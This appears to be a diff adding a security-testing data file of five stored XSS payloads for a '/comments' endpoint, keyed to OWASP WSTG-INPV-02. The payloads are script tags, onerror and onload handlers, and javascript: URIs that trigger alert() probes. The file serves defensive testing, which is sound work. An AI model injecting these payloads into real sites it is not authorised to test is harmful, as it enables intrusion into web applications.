@@ -1,0 +1,37 @@
+[
+  {
+    "id": "XSS-STR-01",
+    "category": "Stored XSS (WSTG-INPV-02)",
+    "target": "/comments",
+    "payload": "<script>alert('XSS-STR-01')</script>",
+    "description": "Basic script tag stored in comment body"
+  },
+  {
+    "id": "XSS-STR-02",
+    "category": "Stored XSS (WSTG-INPV-02)",
+    "target": "/comments",
+    "payload": "<img src=x onerror=alert('XSS-STR-02')>",
+    "description": "Image onerror event handler stored in comment"
+  },
+  {
+    "id": "XSS-STR-03",
+    "category": "Stored XSS (WSTG-INPV-02)",
+    "target": "/comments",
+    "payload": "<svg onload=alert('XSS-STR-03')>",
+    "description": "SVG onload event handler stored in comment"
+  },
+  {
+    "id": "XSS-STR-04",
+    "category": "Stored XSS (WSTG-INPV-02)",
+    "target": "/comments",
+    "payload": "<iframe src=\"javascript:alert('XSS-STR-04')\"></iframe>",
+    "description": "Iframe javascript: URI stored in comment"
+  },
+  {
+    "id": "XSS-STR-05",
+    "category": "Stored XSS (WSTG-INPV-02)",
+    "target": "/comments",
+    "payload": "<a href=\"javascript:alert('XSS-STR-05')\">Click</a>",
+    "description": "Anchor javascript: URI stored in comment"
+  }
+]
